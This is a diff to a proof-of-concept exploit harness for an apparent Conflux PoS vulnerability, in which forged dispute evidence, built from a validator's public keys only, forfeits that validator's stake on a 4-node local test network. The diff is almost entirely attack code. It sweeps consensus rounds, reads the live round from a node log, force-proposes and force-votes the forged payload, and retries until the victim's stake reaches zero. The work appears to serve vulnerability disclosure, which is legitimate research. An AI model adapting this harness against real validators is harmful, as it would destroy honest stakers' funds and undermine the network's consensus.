@@ -1,18 +1,26 @@
 #!/usr/bin/env bash
 # ============================================================================
 # poc.sh — Conflux PoS Forged-Dispute Stake Forfeiture (Finding 1)
-# 4-node localnet confirmation. Harness RACE5.
+# 4-node localnet confirmation. Harness RACE6.
 #
-# Restores what made RACE3 land, keeps what made RACE4 attributable:
-#   * retries allowed (force_propose stamps a fresh timestamp each call; a
-#     single shot per round usually misses the round's acceptance window)
-#   * force-vote on the chosen proposal each attempt (forms QC -> 3-chain commit)
-#   * ONE parent per round (block at round-1), not two competing parents
-#   * all four accounts snapshotted; only the victim may change
-#   * committee claim = "victim excluded", not "total power dropped"
-#   * voting NEVER stopped (stop_voting freezes safety-rules/pacemaker)
+# Root cause of RACE4/RACE5 failures:
+#   The pacemaker advances rounds via TIMEOUTS while the block tree does not
+#   advance (nothing commits). Requiring parent == block at round-1 therefore
+#   skipped every round except h+1, so all shots landed on a stale round.
+#   RACE3 (which passed) used the highest block as parent for SEVERAL rounds.
+#   Round gaps are legal in DiemBFT: a proposal at round r may carry a QC for
+#   a parent at round < r-1.
 #
-# Env: POC_PHASE2=0 -> skip the halt phase (phase 1 alone is a complete PoC)
+# RACE6:
+#   * parent = highest block in the tree (HQC holder), used for all targets
+#   * wide round window above it, PLUS the live pacemaker round read from
+#     node0/pos.log (TRACE) so shots hit the round the network is actually in
+#   * retries allowed (force_propose stamps a fresh timestamp per call)
+#   * force-vote the chosen proposal each attempt (QC -> 3-chain commit)
+#   * voting NEVER stopped
+#   * clean attribution: all four accounts snapshotted; only victim may change
+#
+# Env: POC_PHASE2=0 -> skip halt phase
 # ============================================================================
 set -euo pipefail
 ROOT_DIR="$(cd "$(dirname "${BASH_SOURCE[0]}")" && pwd)"
@@ -21,7 +29,7 @@ OUT="$ROOT_DIR/poc-output"; mkdir -p "$OUT"
 
 echo "=================================================================="
 echo " Conflux PoS — FORGED-DISPUTE STAKE FORFEITURE (Finding 1)"
-echo " harness RACE5 (retries + force-vote restored, clean attribution)"
+echo " harness RACE6 (round-window sweep + live pacemaker round)"
 echo "=================================================================="
 
 echo "[1/6] Toolchain..."
@@ -111,7 +119,7 @@ fn main() {
 RUST_EOF
 ( cd "$ROOT_DIR/tools/dispute_payload_gen" && cargo build --release 2>&1 | tail -3 )
 
-echo "[5/6] Python test (RACE5)..."
+echo "[5/6] Python test (RACE6)..."
 cat > "$ROOT_DIR/integration_tests/tests/test_dispute_forfeit_poc.py" <<'PY'
 """
 LOCALNET CONFIRMATION — Finding 1: forged-dispute stake forfeiture.
@@ -122,28 +130,21 @@ SCOPE
   control. THIS run proves the same payload lands and commits in a real
   4-node network. Delivery uses test_posForcePropose: submission channel only.
 
-WHY RETRIES ARE REQUIRED
-  force_propose stamps a fresh timestamp per call; receivers reject proposals
-  outside the round's acceptance window. A single shot per (node, round)
-  usually misses. RACE4 deduped permanently and got only 48 shots -> no commit.
-  RACE3 retried and got 336 -> committed. Retries are restored here.
-
-WHY FORCE-VOTE IS REQUIRED
-  Without voting the chosen proposal into a QC, the 3-chain never commits.
-
-ATTRIBUTION
-  Repeated forced proposals at one round may differ by timestamp. That is a
-  PROPOSER-side artifact of the debug hook. The victim signs nothing; the
-  dispute evidence stays fabricated. Attribution is enforced by snapshotting
-  all validators and asserting only the target changed.
+ROUND TARGETING (the fix that matters)
+  The pacemaker advances rounds via timeouts even when nothing commits, so the
+  block tree's highest round lags the live round. Requiring parent at round-1
+  (RACE5) skipped every target but h+1 and all shots hit a stale round.
+  Here the highest block is the parent for a WINDOW of rounds, and the live
+  round is additionally read from node0/pos.log (TRACE).
 """
-import os, json, subprocess, time, datetime, pytest
+import os, re, json, subprocess, time, datetime, pytest
 from integration_tests.test_framework.framework_templates import DefaultPoSFramework
 from integration_tests.test_framework.util import wait_until, connect_sample_nodes, sync_blocks
 from integration_tests.test_framework.mininode import start_p2p_connection
 
-HARNESS = "RACE5 (retries + force-vote, clean attribution)"
+HARNESS = "RACE6 (round-window sweep + live pacemaker round)"
 PHASE2 = os.environ.get("POC_PHASE2", "1") == "1"
+WINDOW = 10          # rounds above the highest block to sweep each attempt
 
 
 class DisputeForfeitPoC(DefaultPoSFramework):
@@ -177,9 +178,23 @@ def gen(bls, vrf, epoch, rnd):
 def test_dispute_forfeit_poc(network):
     client, nodes = network.client, network.nodes
     node0 = nodes[0]
+    poslog = os.path.join(network.options.tmpdir, "node0", "pos.log")
 
     def banner(s):
         print("\n" + "=" * 78 + f"\n{s}\n" + "=" * 78, flush=True)
+
+    def live_round():
+        """Last pacemaker round from node0/pos.log (TRACE). None if unavailable."""
+        try:
+            with open(poslog, "rb") as f:
+                f.seek(0, 2); size = f.tell()
+                f.seek(max(0, size - 300_000))
+                tail = f.read().decode("utf-8", "ignore")
+            hits = re.findall(r'"round"\s*:\s*(\d+)', tail) + \
+                   re.findall(r'\bround:\s*(\d+)', tail)
+            return int(hits[-1]) if hits else None
+        except Exception:
+            return None
 
     banner(f"FINDING 1 — 4-node localnet confirmation\nharness: {HARNESS}")
     print("SCOPE: gates proven in-process (with CIP-173 control); this run proves")
@@ -227,7 +242,7 @@ def test_dispute_forfeit_poc(network):
 
     shots = {}
 
-    def sweep(target, max_attempts=60):
+    def sweep(target, max_attempts=70):
         ok = err = 0; samples = []
         for attempt in range(max_attempts):
             blocks = client.pos_get_consensus_blocks()
@@ -242,12 +257,21 @@ def test_dispute_forfeit_poc(network):
             if not by_round:
                 print(f"  FATAL: no parent blocks; raw={blocks}")
                 pytest.fail("cannot derive any parent block")
+
             h = max(by_round)
+            parent = by_round[h]          # highest block = HQC holder
+            lr = live_round()
+
+            targets = set(range(h + 1, h + 1 + WINDOW))
+            if lr is not None:
+                targets.update({lr, lr + 1, max(1, lr - 1)})
+            targets = sorted(r for r in targets if r > 0)
+
             if attempt == 0:
-                print(f"  tree rounds={sorted(by_round)}", flush=True)
-            for r in (h + 1, h, h + 2):
-                parent = by_round.get(r - 1)      # ONE parent per round
-                if parent is None: continue
+                print(f"  tree rounds={sorted(by_round)} live_round={lr}")
+                print(f"  parent={parent[:16]}.. targets={targets}", flush=True)
+
+            for r in targets:
                 for n in nodes:
                     try:
                         n.test_posForcePropose(hex(r), parent, [target["payload"]])
@@ -257,19 +281,21 @@ def test_dispute_forfeit_poc(network):
                         err += 1
                         if len(samples) < 5:
                             samples.append(f"node{n.index} r={r}: {type(e).__name__}: {e}")
-            # RESTORED: vote the chosen proposal into a QC so the 3-chain commits
+
             c = chosen(node0)
             if isinstance(c, dict) and "hash" in c:
                 for n in nodes:
                     try: n.test_posForceVoteProposal(c["hash"])
                     except Exception: pass
-            client.generate_empty_blocks(3)
+
+            client.generate_empty_blocks(2)
             if avail(target["addr"]) == 0:
                 return True, ok, err, samples, attempt + 1
             if (attempt + 1) % 10 == 0:
                 print(f"    attempt {attempt+1}/{max_attempts} ok={ok} err={err} "
+                      f"tree_h={h} live_round={live_round()} "
                       f"available={avail(target['addr'])}", flush=True)
-            time.sleep(0.2)
+            time.sleep(0.1)
         return False, ok, err, samples, max_attempts
 
     banner("PHASE 1 — forged dispute against ONE validator (public keys only)")
@@ -278,11 +304,11 @@ def test_dispute_forfeit_poc(network):
     landed, ok, err, samples, att = sweep(v0)
     print(f"\n  force_propose OK={ok} ERR={err}  attempts={att}")
     for s in samples: print(f"  ERR: {s}")
-    rep = sum(1 for c in shots.values() if c > 1)
-    print(f"  distinct (node,round) pairs={len(shots)}; pairs retried={rep}")
+    rounds_seen = sorted({r for (_n, r) in shots})
+    print(f"  distinct (node,round) pairs={len(shots)}; rounds covered={rounds_seen}")
     print("  NOTE: retries may differ by timestamp — a proposer-side artifact of")
     print("        the debug hook. The victim signs nothing; evidence is fabricated.")
-    assert landed, "dispute never committed — read OK/ERR above"
+    assert landed, "dispute never committed — read OK/ERR and rounds covered above"
     print(f"  dispute COMMITTED at attempt {att}", flush=True)
 
     banner("AFTER PHASE 1 — clean attribution check")
